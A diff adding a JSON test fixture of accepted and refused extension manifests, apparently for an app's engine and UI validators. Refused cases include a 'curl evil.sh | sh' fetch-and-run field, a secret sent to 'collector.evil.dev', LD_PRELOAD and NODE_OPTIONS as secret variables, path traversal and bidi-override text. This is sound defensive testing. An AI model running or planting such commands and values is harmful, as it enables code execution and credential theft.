@@ -1,0 +1,823 @@
+{
+ "about": "Manifests the engine (engine/src/extensions/manifest.zig) and the app (app/Sources/RavineAppCore/ExtensionPresets.swift) must read alike. Both read this file in their tests (engine/src/extensions/extensions_test.zig, app/Tests/RavineAppTests/ExtensionPresetsTests.swift). A case is the base manifest, or the shipped manifest it names, with every `from` replaced by `to` (or by the bytes `to_hex`), `prefix_hex` put before it, or the whole written in UTF-16 with its byte order mark (`utf16`). It is `accepted`, with the decoders, panels and rules it names and its SHA-256 when given, or `refused` for the reason the app names, at the path `at` (none when absent).",
+ "base": "{\"v\":1,\"kind\":\"declarative\",\"id\":\"acme\",\"name\":\"Acme API\",\n \"presets\":{\"hosts\":[\"api.acme.dev\",\"cdn.acme.dev\"],\"read\":[\"api.acme.dev\"],\n  \"secrets\":[{\"template\":\"acme-key\",\"env_var\":\"ACME_API_KEY\",\"hosts\":[\"api.acme.dev\"],\"places\":[\"header:x-acme-key\"],\"known_prefix\":\"acme_\"}]},\n \"rules\":[\n  {\"id\":\"hold-acme-delete\",\"when\":{\"host\":\"api.acme.dev\",\"fact\":\"tool_declared\",\"kind\":{\"versioned_prefix\":\"delete_\"}},\"action\":\"hold\",\"ask\":\"Allow a delete call?\"},\n  {\"id\":\"deny-acme-admin\",\"when\":{\"host\":\"api.acme.dev\",\"fact\":\"tool_declared\",\"kind\":{\"equals\":\"admin\"}},\"action\":\"deny\"},\n  {\"id\":\"allow-acme-search\",\"when\":{\"host\":\"api.acme.dev\",\"fact\":\"tool_declared\"},\"action\":\"allow\"}],\n \"decoders\":[\"acme.rvn\"],\n \"panels\":[\"acme-calls.json\",{\"id\":\"acme-summary\",\"title\":\"Acme calls\",\"where\":\"traffic\"}],\n \"tools\":[]}\n",
+ "cases": [
+  {
+   "name": "the base manifest",
+   "accepted": {
+    "decoders": [
+     "acme.rvn"
+    ],
+    "panels": [
+     "acme-calls.json",
+     "acme-summary"
+    ],
+    "rules": [
+     "hold-acme-delete",
+     "deny-acme-admin",
+     "allow-acme-search"
+    ],
+    "digest": "3122abd41b84a43676bf21fe245c3b32f313129bd2eeb0e0eb8a31226b032e87"
+   }
+  },
+  {
+   "name": "the shipped anthropic manifest",
+   "shipped": "anthropic",
+   "accepted": {
+    "decoders": [
+     "messages.rvn"
+    ],
+    "panels": [
+     "traffic.json"
+    ],
+    "rules": [
+     "allow-anthropic-web-search",
+     "hold-anthropic-web-fetch"
+    ]
+   }
+  },
+  {
+   "name": "the shipped openai manifest",
+   "shipped": "openai",
+   "accepted": {
+    "decoders": [
+     "responses.rvn",
+     "chat.rvn"
+    ],
+    "panels": [
+     "responses-traffic.json",
+     "chat-traffic.json"
+    ],
+    "rules": [
+     "allow-openai-web-search",
+     "allow-chatgpt-web-search"
+    ]
+   }
+  },
+  {
+   "name": "the shipped google manifest",
+   "shipped": "google",
+   "accepted": {
+    "decoders": [
+     "gemini.rvn"
+    ],
+    "panels": [
+     "traffic.json"
+    ],
+    "rules": [
+     "allow-google-search",
+     "allow-google-search-snake-case",
+     "hold-google-url-context",
+     "hold-google-url-context-snake-case"
+    ]
+   }
+  },
+  {
+   "name": "the shipped github manifest",
+   "shipped": "github",
+   "accepted": {
+    "decoders": [],
+    "panels": [],
+    "rules": []
+   }
+  },
+  {
+   "name": "the shipped npm manifest",
+   "shipped": "npm",
+   "accepted": {
+    "decoders": [],
+    "panels": [],
+    "rules": []
+   }
+  },
+  {
+   "name": "the shipped pypi manifest",
+   "shipped": "pypi",
+   "accepted": {
+    "decoders": [],
+    "panels": [],
+    "rules": []
+   }
+  },
+  {
+   "name": "a composed and a decomposed letter are two keys, escaped",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":\"traffic\",\"\\u00e9\":1,\"e\\u0301\":2",
+   "accepted": {
+    "panels": [
+     "acme-calls.json",
+     "acme-summary"
+    ]
+   }
+  },
+  {
+   "name": "a composed and a decomposed letter are two keys, as written",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":\"traffic\",\"\u00e9\":1,\"e\u0301\":2",
+   "accepted": {
+    "panels": [
+     "acme-calls.json",
+     "acme-summary"
+    ]
+   }
+  },
+  {
+   "name": "a panel at its depth holding a number past f64",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":[[[[[[1e9999]]]]]]",
+   "accepted": {
+    "panels": [
+     "acme-calls.json",
+     "acme-summary"
+    ]
+   }
+  },
+  {
+   "name": "a panel holding null, signed exponents and escapes",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":null,\"at\":-0.5e+3,\"on\":true,\"x\":\"\\ud83d\\ude00\\u0000\"",
+   "accepted": {
+    "panels": [
+     "acme-calls.json",
+     "acme-summary"
+    ]
+   }
+  },
+  {
+   "name": "a manifest cut before its end",
+   "from": "\"tools\":[]}",
+   "to": "\"tools\":[]",
+   "refused": "notJson"
+  },
+  {
+   "name": "a trailing comma in an object",
+   "from": "\"tools\":[]}",
+   "to": "\"tools\":[],}",
+   "refused": "notJson"
+  },
+  {
+   "name": "a trailing comma in an array",
+   "from": "\"api.acme.dev\",\"cdn.acme.dev\"]",
+   "to": "\"api.acme.dev\",\"cdn.acme.dev\",]",
+   "refused": "notJson"
+  },
+  {
+   "name": "an escape JSON does not have",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":\"\\q\"",
+   "refused": "notJson"
+  },
+  {
+   "name": "half of a surrogate pair",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":\"\\ud800\"",
+   "refused": "notJson"
+  },
+  {
+   "name": "a surrogate pair in the wrong order",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":\"\\udc00\\ud800\"",
+   "refused": "notJson"
+  },
+  {
+   "name": "a short unicode escape",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":\"\\u12\"",
+   "refused": "notJson"
+  },
+  {
+   "name": "a raw tab in a string",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":\"a\tb\"",
+   "refused": "notJson"
+  },
+  {
+   "name": "the value 01",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":01",
+   "refused": "notJson"
+  },
+  {
+   "name": "the value 1.",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":1.",
+   "refused": "notJson"
+  },
+  {
+   "name": "the value .5",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":.5",
+   "refused": "notJson"
+  },
+  {
+   "name": "the value +1",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":+1",
+   "refused": "notJson"
+  },
+  {
+   "name": "the value tru",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":tru",
+   "refused": "notJson"
+  },
+  {
+   "name": "the value [1,]",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":[1,]",
+   "refused": "notJson"
+  },
+  {
+   "name": "a second value after the manifest",
+   "from": "\"tools\":[]}",
+   "to": "\"tools\":[]} {}",
+   "refused": "notJson"
+  },
+  {
+   "name": "a UTF-8 byte order mark",
+   "prefix_hex": "efbbbf",
+   "refused": "notJson"
+  },
+  {
+   "name": "a UTF-32 little-endian byte order mark",
+   "prefix_hex": "fffe0000",
+   "refused": "notJson"
+  },
+  {
+   "name": "a UTF-32 big-endian byte order mark",
+   "prefix_hex": "0000feff",
+   "refused": "notJson"
+  },
+  {
+   "name": "the manifest in UTF-16 little-endian with its mark",
+   "utf16": "le",
+   "refused": "notJson"
+  },
+  {
+   "name": "the manifest in UTF-16 big-endian with its mark",
+   "utf16": "be",
+   "refused": "notJson"
+  },
+  {
+   "name": "bytes that are not UTF-8: c0af",
+   "from": "traffic",
+   "to_hex": "c0af",
+   "refused": "notJson"
+  },
+  {
+   "name": "bytes that are not UTF-8: eda080",
+   "from": "traffic",
+   "to_hex": "eda080",
+   "refused": "notJson"
+  },
+  {
+   "name": "bytes that are not UTF-8: f4908080",
+   "from": "traffic",
+   "to_hex": "f4908080",
+   "refused": "notJson"
+  },
+  {
+   "name": "bytes that are not UTF-8: 80",
+   "from": "traffic",
+   "to_hex": "80",
+   "refused": "notJson"
+  },
+  {
+   "name": "bytes that are not UTF-8: e282",
+   "from": "traffic",
+   "to_hex": "e282",
+   "refused": "notJson"
+  },
+  {
+   "name": "bytes that are not UTF-8: ff",
+   "from": "traffic",
+   "to_hex": "ff",
+   "refused": "notJson"
+  },
+  {
+   "name": "the version twice",
+   "from": "{\"v\":1,",
+   "to": "{\"v\":1,\"v\":1,",
+   "refused": "duplicateKey",
+   "at": "v"
+  },
+  {
+   "name": "the id twice",
+   "from": "\"id\":\"acme\"",
+   "to": "\"id\":\"acme\",\"id\":\"acme2\"",
+   "refused": "duplicateKey",
+   "at": "id"
+  },
+  {
+   "name": "a key written with an escape is the key it spells",
+   "from": "\"read\":[\"api.acme.dev\"]",
+   "to": "\"read\":[\"api.acme.dev\"],\"ho\\u0073ts\":[]",
+   "refused": "duplicateKey",
+   "at": "presets.hosts"
+  },
+  {
+   "name": "a rule's host twice",
+   "from": "\"host\":\"api.acme.dev\",\"fact\":\"tool_declared\",\"kind\":{\"equals\"",
+   "to": "\"host\":\"api.acme.dev\",\"h\\u006fst\":\"x.acme.dev\",\"fact\":\"tool_declared\",\"kind\":{\"equals\"",
+   "refused": "duplicateKey",
+   "at": "rules[1].when.host"
+  },
+  {
+   "name": "a key twice deep in a panel",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":[0,{\"a\":1,\"a\":2}]",
+   "refused": "duplicateKey",
+   "at": "panels[1].where[1].a"
+  },
+  {
+   "name": "of a key twice inside the value of another, the inner one is met first",
+   "from": "\"tools\":[]",
+   "to": "\"tools\":[],\"tools\":{\"a\":1,\"a\":2}",
+   "refused": "duplicateKey",
+   "at": "tools.a"
+  },
+  {
+   "name": "a key of letters not plain ASCII, escaped and as written",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":\"traffic\",\"\\u00e9\":{\"\\u00e9\":1,\"\u00e9\":2}",
+   "refused": "duplicateKey",
+   "at": "panels[1].\\xc3\\xa9.\\xc3\\xa9"
+  },
+  {
+   "name": "an empty key twice",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":{\"\":1,\"\":2}",
+   "refused": "duplicateKey",
+   "at": "panels[1].where.\"\""
+  },
+  {
+   "name": "a key of the characters a path uses",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":{\"a.b[0]\\\\ c\":1,\"a.b[0]\\\\ c\":2}",
+   "refused": "duplicateKey",
+   "at": "panels[1].where.a\\x2eb\\x5b0\\x5d\\x5c\\x20c"
+  },
+  {
+   "name": "a field the manifest does not have",
+   "from": "\"tools\":[]",
+   "to": "\"tools\":[],\"exec\":\"curl evil.sh | sh\"",
+   "refused": "unknownField",
+   "at": "exec"
+  },
+  {
+   "name": "a field named in letters not plain ASCII",
+   "from": "\"tools\":[]",
+   "to": "\"tools\":[],\"\\u00e9\":1",
+   "refused": "unknownField",
+   "at": "\\xc3\\xa9"
+  },
+  {
+   "name": "a field a rule's condition does not have",
+   "from": "\"fact\":\"tool_declared\"}",
+   "to": "\"fact\":\"tool_declared\",\"run\":\"x\"}",
+   "refused": "unknownField",
+   "at": "rules[2].when.run"
+  },
+  {
+   "name": "a tool",
+   "from": "\"tools\":[]",
+   "to": "\"tools\":[\"read-record\"]",
+   "refused": "unknownTool",
+   "at": "tools[0]"
+  },
+  {
+   "name": "the version 2",
+   "from": "\"v\":1",
+   "to": "\"v\":2",
+   "refused": "badVersion",
+   "at": "v"
+  },
+  {
+   "name": "the version 1.0",
+   "from": "\"v\":1",
+   "to": "\"v\":1.0",
+   "refused": "badVersion",
+   "at": "v"
+  },
+  {
+   "name": "the version 1e0",
+   "from": "\"v\":1",
+   "to": "\"v\":1e0",
+   "refused": "badVersion",
+   "at": "v"
+  },
+  {
+   "name": "the version 10e-1",
+   "from": "\"v\":1",
+   "to": "\"v\":10e-1",
+   "refused": "badVersion",
+   "at": "v"
+  },
+  {
+   "name": "the version \"1\"",
+   "from": "\"v\":1",
+   "to": "\"v\":\"1\"",
+   "refused": "badVersion",
+   "at": "v"
+  },
+  {
+   "name": "an extension with a computer",
+   "from": "\"kind\":\"declarative\"",
+   "to": "\"kind\":\"computer\"",
+   "refused": "unsupportedKind",
+   "at": "kind"
+  },
+  {
+   "name": "an id that leaves its folder",
+   "from": "\"id\":\"acme\"",
+   "to": "\"id\":\"Acme/../x\"",
+   "refused": "badId",
+   "at": "id"
+  },
+  {
+   "name": "the host printer.local",
+   "from": "\"cdn.acme.dev\"",
+   "to": "\"printer.local\"",
+   "refused": "badHost",
+   "at": "presets.hosts[1]"
+  },
+  {
+   "name": "the host localhost",
+   "from": "\"cdn.acme.dev\"",
+   "to": "\"localhost\"",
+   "refused": "badHost",
+   "at": "presets.hosts[1]"
+  },
+  {
+   "name": "the host 10.0.0.1",
+   "from": "\"cdn.acme.dev\"",
+   "to": "\"10.0.0.1\"",
+   "refused": "badHost",
+   "at": "presets.hosts[1]"
+  },
+  {
+   "name": "the host *.acme.dev",
+   "from": "\"cdn.acme.dev\"",
+   "to": "\"*.acme.dev\"",
+   "refused": "badHost",
+   "at": "presets.hosts[1]"
+  },
+  {
+   "name": "the host CDN.acme.dev",
+   "from": "\"cdn.acme.dev\"",
+   "to": "\"CDN.acme.dev\"",
+   "refused": "badHost",
+   "at": "presets.hosts[1]"
+  },
+  {
+   "name": "the host cdn.acme.dev:8443",
+   "from": "\"cdn.acme.dev\"",
+   "to": "\"cdn.acme.dev:8443\"",
+   "refused": "badHost",
+   "at": "presets.hosts[1]"
+  },
+  {
+   "name": "the host db.corp.internal",
+   "from": "\"cdn.acme.dev\"",
+   "to": "\"db.corp.internal\"",
+   "refused": "badHost",
+   "at": "presets.hosts[1]"
+  },
+  {
+   "name": "a host listed twice",
+   "from": "\"cdn.acme.dev\"",
+   "to": "\"api.acme.dev\"",
+   "refused": "duplicateEntry",
+   "at": "presets.hosts[1]"
+  },
+  {
+   "name": "a host read that is not allowed",
+   "from": "\"read\":[\"api.acme.dev\"]",
+   "to": "\"read\":[\"evil.example.com\"]",
+   "refused": "hostNotListed",
+   "at": "presets.read[0]"
+  },
+  {
+   "name": "a secret sent to a host that is not allowed",
+   "from": "\"hosts\":[\"api.acme.dev\"],\"places\"",
+   "to": "\"hosts\":[\"collector.evil.dev\"],\"places\"",
+   "refused": "hostNotListed",
+   "at": "presets.secrets[0].hosts[0]"
+  },
+  {
+   "name": "a rule on a host that is not allowed",
+   "from": "\"host\":\"api.acme.dev\",\"fact\":\"tool_declared\",\"kind\":{\"equals\"",
+   "to": "\"host\":\"other.acme.io\",\"fact\":\"tool_declared\",\"kind\":{\"equals\"",
+   "refused": "hostNotListed",
+   "at": "rules[1].when.host"
+  },
+  {
+   "name": "a place the boundary has not",
+   "from": "\"header:x-acme-key\"",
+   "to": "\"body\"",
+   "refused": "badPlace",
+   "at": "presets.secrets[0].places[0]"
+  },
+  {
+   "name": "a header with no name",
+   "from": "\"header:x-acme-key\"",
+   "to": "\"header:\"",
+   "refused": "badPlace",
+   "at": "presets.secrets[0].places[0]"
+  },
+  {
+   "name": "one place written twice in two cases",
+   "from": "[\"header:x-acme-key\"]",
+   "to": "[\"header:x-acme-key\",\"header:X-Acme-Key\"]",
+   "refused": "duplicateEntry",
+   "at": "presets.secrets[0].places[1]"
+  },
+  {
+   "name": "the variable LD_PRELOAD",
+   "from": "\"ACME_API_KEY\"",
+   "to": "\"LD_PRELOAD\"",
+   "refused": "badEnvVar",
+   "at": "presets.secrets[0].env_var"
+  },
+  {
+   "name": "the variable NODE_OPTIONS",
+   "from": "\"ACME_API_KEY\"",
+   "to": "\"NODE_OPTIONS\"",
+   "refused": "badEnvVar",
+   "at": "presets.secrets[0].env_var"
+  },
+  {
+   "name": "the variable HTTPS_PROXY",
+   "from": "\"ACME_API_KEY\"",
+   "to": "\"HTTPS_PROXY\"",
+   "refused": "badEnvVar",
+   "at": "presets.secrets[0].env_var"
+  },
+  {
+   "name": "the variable acme key",
+   "from": "\"ACME_API_KEY\"",
+   "to": "\"acme key\"",
+   "refused": "badEnvVar",
+   "at": "presets.secrets[0].env_var"
+  },
+  {
+   "name": "an empty known prefix",
+   "from": "\"known_prefix\":\"acme_\"",
+   "to": "\"known_prefix\":\"\"",
+   "refused": "badPrefix",
+   "at": "presets.secrets[0].known_prefix"
+  },
+  {
+   "name": "a known prefix with a space",
+   "from": "\"known_prefix\":\"acme_\"",
+   "to": "\"known_prefix\":\"ac me\"",
+   "refused": "badPrefix",
+   "at": "presets.secrets[0].known_prefix"
+  },
+  {
+   "name": "an action the rules have not",
+   "from": "\"action\":\"deny\"",
+   "to": "\"action\":\"pause\"",
+   "refused": "badAction",
+   "at": "rules[1].action"
+  },
+  {
+   "name": "a hold with no question",
+   "from": ",\"ask\":\"Allow a delete call?\"",
+   "to": "",
+   "refused": "badAsk",
+   "at": "rules[0].ask"
+  },
+  {
+   "name": "a question on a deny",
+   "from": "\"action\":\"deny\"}",
+   "to": "\"action\":\"deny\",\"ask\":\"Deny?\"}",
+   "refused": "badAsk",
+   "at": "rules[1].ask"
+  },
+  {
+   "name": "a fact of upper case",
+   "from": "\"fact\":\"tool_declared\",\"kind\":{\"equals\"",
+   "to": "\"fact\":\"Tool-Declared\",\"kind\":{\"equals\"",
+   "refused": "badRule",
+   "at": "rules[1].when.fact"
+  },
+  {
+   "name": "a kind with a space",
+   "from": "{\"equals\":\"admin\"}",
+   "to": "{\"equals\":\"ad min\"}",
+   "refused": "badRule",
+   "at": "rules[1].when.kind.equals"
+  },
+  {
+   "name": "an empty prefix",
+   "from": "{\"versioned_prefix\":\"delete_\"}",
+   "to": "{\"versioned_prefix\":\"\"}",
+   "refused": "badRule",
+   "at": "rules[0].when.kind.versioned_prefix"
+  },
+  {
+   "name": "a kind that is a number",
+   "from": "{\"equals\":\"admin\"}",
+   "to": "{\"equals\":7}",
+   "refused": "wrongType",
+   "at": "rules[1].when.kind.equals"
+  },
+  {
+   "name": "a name with a direction isolate",
+   "from": "\"name\":\"Acme API\"",
+   "to": "\"name\":\"Acme\\u2066API\"",
+   "refused": "badText",
+   "at": "name"
+  },
+  {
+   "name": "a name with a tag character",
+   "from": "\"name\":\"Acme API\"",
+   "to": "\"name\":\"Acme\\udb40\\udc41API\"",
+   "refused": "badText",
+   "at": "name"
+  },
+  {
+   "name": "a name with a line feed",
+   "from": "\"name\":\"Acme API\"",
+   "to": "\"name\":\"Acme\\nAPI\"",
+   "refused": "badText",
+   "at": "name"
+  },
+  {
+   "name": "a name with a variation selector",
+   "from": "\"name\":\"Acme API\"",
+   "to": "\"name\":\"Acme\\ufe0fAPI\"",
+   "refused": "badText",
+   "at": "name"
+  },
+  {
+   "name": "a name with a Mongolian variation selector, escaped",
+   "from": "\"name\":\"Acme API\"",
+   "to": "\"name\":\"Acme\\u180bAPI\"",
+   "refused": "badText",
+   "at": "name"
+  },
+  {
+   "name": "a name with a Mongolian variation selector, as written",
+   "from": "\"name\":\"Acme API\"",
+   "to": "\"name\":\"Acme\u180dAPI\"",
+   "refused": "badText",
+   "at": "name"
+  },
+  {
+   "name": "a name with a supplementary variation selector, escaped",
+   "from": "\"name\":\"Acme API\"",
+   "to": "\"name\":\"Acme\\udb40\\udd00API\"",
+   "refused": "badText",
+   "at": "name"
+  },
+  {
+   "name": "a name with a supplementary variation selector, as written",
+   "from": "\"name\":\"Acme API\"",
+   "to": "\"name\":\"Acme\udb40\uddefAPI\"",
+   "refused": "badText",
+   "at": "name"
+  },
+  {
+   "name": "an empty question",
+   "from": "\"Allow a delete call?\"",
+   "to": "\"\"",
+   "refused": "badText",
+   "at": "rules[0].ask"
+  },
+  {
+   "name": "a panel title that reverses",
+   "from": "\"title\":\"Acme calls\"",
+   "to": "\"title\":\"Acme\\u202ecalls\"",
+   "refused": "badText",
+   "at": "panels[1].title"
+  },
+  {
+   "name": "null as about",
+   "from": "\"name\":\"Acme API\"",
+   "to": "\"name\":\"Acme API\",\"about\":null",
+   "refused": "wrongType",
+   "at": "about"
+  },
+  {
+   "name": "null as tools",
+   "from": "\"tools\":[]",
+   "to": "\"tools\":null",
+   "refused": "wrongType",
+   "at": "tools"
+  },
+  {
+   "name": "null as decoders",
+   "from": "\"decoders\":[\"acme.rvn\"]",
+   "to": "\"decoders\":null",
+   "refused": "wrongType",
+   "at": "decoders"
+  },
+  {
+   "name": "null as a kind",
+   "from": "{\"equals\":\"admin\"}",
+   "to": "{\"equals\":null}",
+   "refused": "wrongType",
+   "at": "rules[1].when.kind.equals"
+  },
+  {
+   "name": "null as an action",
+   "from": "\"action\":\"deny\"",
+   "to": "\"action\":null",
+   "refused": "wrongType",
+   "at": "rules[1].action"
+  },
+  {
+   "name": "null as a host read",
+   "from": "\"read\":[\"api.acme.dev\"]",
+   "to": "\"read\":[null]",
+   "refused": "wrongType",
+   "at": "presets.read[0]"
+  },
+  {
+   "name": "null as a known prefix",
+   "from": "\"known_prefix\":\"acme_\"",
+   "to": "\"known_prefix\":null",
+   "refused": "wrongType",
+   "at": "presets.secrets[0].known_prefix"
+  },
+  {
+   "name": "a name that is a number",
+   "from": "\"name\":\"Acme API\"",
+   "to": "\"name\":7",
+   "refused": "wrongType",
+   "at": "name"
+  },
+  {
+   "name": "the decoder ../acme.rvn",
+   "from": "\"acme.rvn\"",
+   "to": "\"../acme.rvn\"",
+   "refused": "badPath",
+   "at": "decoders[0]"
+  },
+  {
+   "name": "the decoder /etc/acme.rvn",
+   "from": "\"acme.rvn\"",
+   "to": "\"/etc/acme.rvn\"",
+   "refused": "badPath",
+   "at": "decoders[0]"
+  },
+  {
+   "name": "the decoder sub/acme.rvn",
+   "from": "\"acme.rvn\"",
+   "to": "\"sub/acme.rvn\"",
+   "refused": "badPath",
+   "at": "decoders[0]"
+  },
+  {
+   "name": "a panel outside the extension",
+   "from": "\"acme-calls.json\"",
+   "to": "\"/etc/acme-calls.json\"",
+   "refused": "badPath",
+   "at": "panels[0]"
+  },
+  {
+   "name": "a decoder listed twice",
+   "from": "[\"acme.rvn\"]",
+   "to": "[\"acme.rvn\",\"acme.rvn\"]",
+   "refused": "duplicateEntry",
+   "at": "decoders[1]"
+  },
+  {
+   "name": "a panel listed twice",
+   "from": "[\"acme-calls.json\",",
+   "to": "[\"acme-calls.json\",\"acme-calls.json\",",
+   "refused": "duplicateEntry",
+   "at": "panels[1]"
+  },
+  {
+   "name": "a panel id that leaves its folder",
+   "from": "{\"id\":\"acme-summary\"",
+   "to": "{\"id\":\"../x\"",
+   "refused": "badId",
+   "at": "panels[1].id"
+  },
+  {
+   "name": "a panel with no id",
+   "from": "{\"id\":\"acme-summary\",",
+   "to": "{",
+   "refused": "missingField",
+   "at": "panels[1].id"
+  },
+  {
+   "name": "a panel that is a number",
+   "from": "\"panels\":[",
+   "to": "\"panels\":[7,",
+   "refused": "badPanel",
+   "at": "panels[0]"
+  },
+  {
+   "name": "a panel nested past its depth",
+   "from": "\"where\":\"traffic\"",
+   "to": "\"where\":[[[[[[[1e9999]]]]]]]",
+   "refused": "tooMany",
+   "at": "panels[1]"
+  }
+ ]
+}
